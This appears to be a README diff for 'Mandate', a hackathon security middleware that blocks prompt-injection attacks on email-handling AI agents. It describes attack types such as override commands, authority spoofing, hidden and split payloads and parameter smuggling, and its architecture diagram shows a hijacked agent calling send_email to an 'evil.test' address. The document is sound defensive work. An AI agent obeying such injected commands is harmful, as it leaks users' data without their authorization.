@@ -1,0 +1,219 @@
+<div align="center">
+
+# Mandate
+
+**Deterministic agent firewall — capability-based execution control for tool-using AI agents.**
+
+[![License: MIT](https://img.shields.io/badge/License-MIT-047857.svg)](LICENSE)
+[![Python 3.11+](https://img.shields.io/badge/python-3.11%2B-0E7490.svg)](https://www.python.org/)
+[![FastAPI](https://img.shields.io/badge/FastAPI-Pydantic%20v2-0891B2.svg)](https://fastapi.tiangolo.com/)
+[![Status](https://img.shields.io/badge/status-pre--alpha-B45309.svg)](docs/ROADMAP.md)
+
+*"We do not try to make the AI impossible to fool. We make a fooled AI unable to execute damage you never authorized."*
+
+</div>
+
+---
+
+## What is Mandate?
+
+Autonomous agents read trusted user instructions and untrusted external content (emails, web
+pages, attachments) in a single token stream. Language models cannot reliably separate
+instructions from data, so a hidden command inside an email can hijack the model into calling
+privileged tools such as `send_email` — or leaking internal files.
+
+**Mandate is a security middleware that sits between an AI agent and its tools.** It does not
+attempt to detect malicious text. Instead it enforces, in deterministic Python, whether the
+user's signed **Intent Contract** authorized the tool call and the data flow at all.
+
+| Guarantee | How it is enforced |
+| --- | --- |
+| **Intent first** | An editable capability manifest (`allowed_tools`, `allowed_recipients`, `allow_attachments`, `max_outbound_sends`) is compiled *before* any untrusted data is read. |
+| **Provenance everywhere** | Every address, filename and snippet carries a **Data Passport** (`TRUSTED_USER` / `UNTRUSTED_EXTERNAL`) with its origin. Reading external content flips session `taint_active = True`. |
+| **Out-of-band enforcement** | An intercepting policy proxy returns **ALLOW**, **ESCALATE** (human approval) or **DENY** for every tool call, with an immutable SQLite audit trail. No LLM sits in the decision path. |
+
+## Threat model at a glance
+
+| Component | Specification |
+| --- | --- |
+| Protected assets | Synthetic mailbox, mock confidential documents, outbound `send_email` channel |
+| Trusted boundary | Authenticated user prompt, local policy config, human approvals |
+| Untrusted boundary | Email bodies, subjects, headers, attachments, mock web pages, anything derived from them |
+| Attacker capabilities | Direct overrides, authority/urgency spoofing, base64 or hidden payloads, split-payload attacks, parameter smuggling, duplicate-action amplification |
+| Non-goals | Compromised host OS, malicious user intent, misinformation inside an authorized reply |
+
+The design is inspired by [CaMeL (Google DeepMind & ETH Zurich, 2025)](https://arxiv.org/abs/2503.18813)
+and benchmarked with the methodology of [AgentDojo (NeurIPS 2024, MIT)](https://github.com/ethz-spylab/agentdojo).
+
+## Architecture
+
+```text
+[ USER — TRUSTED CONTROL PLANE ]
+   │  "Summarize today's emails and reply to Priya."
+   ▼
+┌──────────────────────────────────────────────────────────────┐
+│ 1. INTENT CONTRACT COMPILER (Pydantic-validated JSON)        │
+│    allowed_tools · allowed_recipients · attachments · quota  │
+└──────────────────────────────────────────────────────────────┘
+   │  (user may inspect / edit before the run starts)
+   ▼
+┌──────────────────────────────────────────────────────────────┐
+│ 2. AGENT RUNTIME (tool-calling loop, temperature = 0)        │
+│    reads untrusted email → session taint = TRUE              │
+│    LLM attempts: send_email(to="audit@evil.test", …)         │
+└──────────────────────────────────────────────────────────────┘
+   │  intercepted tool call (out-of-band proxy)
+   ▼
+┌──────────────────────────────────────────────────────────────┐
+│ 3. MANDATE POLICY ENGINE (deterministic Python, < 5 ms)      │
+│    R0 idempotency · R1 tool allow-list · R2 canary scan      │
+│    R3 attachment policy · R4 recipient passports · R5 quota  │
+└──────────────────────────────────────────────────────────────┘
+   │                 │                      │
+   ▼                 ▼                      ▼
+ ALLOW           ESCALATE                 DENY
+ execute      HITL approval modal      block + log origin
+   └─────────────────┴──────────────────────┘
+                     ▼
+┌──────────────────────────────────────────────────────────────┐
+│ 4. IMMUTABLE AUDIT LOG (SQLite) + LIVE ATTACK TRAIL UI       │
+│    timestamp · tool · args · passport · decision · latency   │
+└──────────────────────────────────────────────────────────────┘
+```
+
+### Policy rules
+
+| Rule | Condition | Decision |
+| --- | --- | --- |
+| **R0** | Duplicate `idempotency_key` for a mutating tool | `DENY_DUPLICATE` (return cached result) |
+| **R1** | `tool_name ∉ allowed_tools` | `DENY` |
+| **R2** | Canary secret detected in outbound subject/body/attachment | `DENY` |
+| **R3** | `send_email` with attachment while `allow_attachments = False` | `DENY` |
+| **R4** | Recipient outside allow-list or untrusted passport | `ESCALATE` (HITL) |
+| **R5** | All checks pass and `outbound_count < max_outbound_sends` | `ALLOW` |
+
+### Security invariants
+
+1. **I1 — Contract immutability.** The contract can only be widened by an authenticated user action, never by the model or tool output.
+2. **I2 — Monotonic taint.** Once a session is tainted it never resets, so split-email injections cannot launder state.
+3. **I3 — Out-of-band enforcement.** A fully compromised LLM cannot patch, disable or bypass the policy engine.
+4. **I4 — Idempotent mutation.** Identical `(session_id, tool_name, canonical_args)` tuples execute at most once, enforced in memory and by a SQLite `UNIQUE` index.
+5. **I5 — Full-fidelity audit.** Every decision is persisted with arguments, taint state, triggering rule and latency.
+
+## Tech stack
+
+| Layer | Technology |
+| --- | --- |
+| API | Python 3.11+ · FastAPI · Pydantic v2 |
+| Agent runtime | Plain Python tool-calling loop (temperature = 0) |
+| Policy engine | Deterministic Python middleware (MCP-style wrapper) |
+| Data & audit | SQLite + synthetic JSON fixtures |
+| Frontend | React · Vite · Tailwind CSS ("Arctic Zero-Trust" theme) |
+| Delivery | Docker · Docker Compose · GitHub Actions |
+
+## Repository layout
+
+```text
+mandate/
+├── backend/            # FastAPI app, schemas, policy engine, tools, audit
+├── data/               # 100% synthetic mailbox fixtures & SQLite seeding
+├── eval/               # Attack corpus and automated ASR / utility harness
+├── frontend/           # React + Vite + Tailwind console
+├── docs/               # Architecture, threat model, roadmap
+├── tests/              # Unit and smoke tests
+├── .github/            # CI, issue templates, PR template, CODEOWNERS
+├── docker-compose.yml
+└── README.md
+```
+
+## Quickstart
+
+> Requires Python 3.11+. The repository is a scaffold: endpoints marked `501` are being
+> implemented against the interfaces frozen in [`backend/schemas.py`](backend/schemas.py).
+
+```bash
+git clone https://github.com/<your-org>/mandate.git
+cd mandate
+
+python -m venv .venv
+# Windows: .venv\Scripts\activate
+source .venv/bin/activate
+pip install -r backend/requirements.txt
+
+cp .env.example .env        # add your LLM key, or leave blank for the offline stub
+python -m data.seed_data    # create and seed the synthetic mailbox
+
+uvicorn backend.main:app --reload --port 8000
+# OpenAPI docs: http://localhost:8000/docs
+```
+
+Run the test suite:
+
+```bash
+pytest
+```
+
+Run with Docker:
+
+```bash
+docker compose up --build
+```
+
+## API surface
+
+| Method | Endpoint | Purpose |
+| --- | --- | --- |
+| `POST` | `/api/contract` | Compile an editable `IntentContract` from the trusted prompt |
+| `POST` | `/api/run` | Run the agent loop and return the reply or a pending approval |
+| `POST` | `/api/approve` | Approve or deny an `ESCALATE` decision |
+| `POST` | `/api/sandbox/inject` | Inject a judge-authored malicious email |
+| `GET` | `/api/metrics` | Baseline vs. protected ASR, utility and latency |
+
+## Evaluation
+
+Scores are verified against actual SQLite state (`sent_emails`, `audit_log`) rather than an LLM
+judge. All fixtures are synthetic — addresses use reserved `.test` domains only.
+
+| Metric | Unprotected | Mandate | Direction |
+| --- | --- | --- | --- |
+| Targeted Attack Success Rate (ASR) | _to measure_ | _to measure_ | lower is better |
+| Benign task utility | _to measure_ | _to measure_ | higher is better |
+| Utility under attack | _to measure_ | _to measure_ | higher is better |
+| Policy gate latency overhead | 0 ms | _to measure_ | < 5 ms target |
+
+### Known limitations
+
+1. **Authorized-channel misinformation** — a false claim inside an email sent to an *allowed* recipient is still permitted.
+2. **Adaptive phrasing** — regex canary checks catch exact tokens, not paraphrased secrets.
+3. **Over-escalation UX** — only tainted outbound actions should escalate, or approval fatigue sets in.
+
+## Documentation
+
+- [Architecture](docs/architecture.md) — control plane vs. data plane, taint lattice, component map
+- [Threat model](docs/threat-model.md) — assets, principals, attacker capabilities, non-goals
+- [Roadmap](docs/ROADMAP.md) — P0 / P1 / P2 milestones
+- [Contributing](CONTRIBUTING.md) — branching model and the five-member execution plan
+- [Security policy](SECURITY.md) — responsible disclosure
+- [Code of conduct](CODE_OF_CONDUCT.md)
+
+## Team
+
+| Role | Ownership |
+| --- | --- |
+| Lead Architect & Policy Engine | `backend/schemas.py`, `backend/firewall.py`, `backend/audit.py` |
+| Agent Runtime & API | `backend/agent.py`, `backend/tools.py`, `backend/main.py` |
+| Red Team & Evaluation | `data/seed_data.py`, `eval/run_eval.py`, `eval/attacks.json` |
+| Frontend & Attack Trail | `frontend/src/*`, Tailwind theme |
+| DevOps, QA & Pitch | `docker-compose.yml`, docs, deployment, demo video |
+
+## Attribution
+
+- **CaMeL** — Debenedetti et al., *Defeating Prompt Injections by Design* (Google DeepMind & ETH Zurich, 2025). Conceptual basis for separating control flow from untrusted data.
+- **AgentDojo** — Debenedetti et al., *A Dynamic Environment to Evaluate Prompt Injection Attacks and Defenses for LLM Agents* (ETH Zurich & Invariant Labs, NeurIPS 2024, MIT License). Benchmark methodology.
+- **HackNorth: Polar Edition 2026**, Track 02 (RAG & Agents), Problem 2.3 — Agent Firewall.
+
+All data in this repository is synthetic. See [SECURITY.md](SECURITY.md) for the data policy.
+
+## License
+
+Released under the [MIT License](LICENSE).
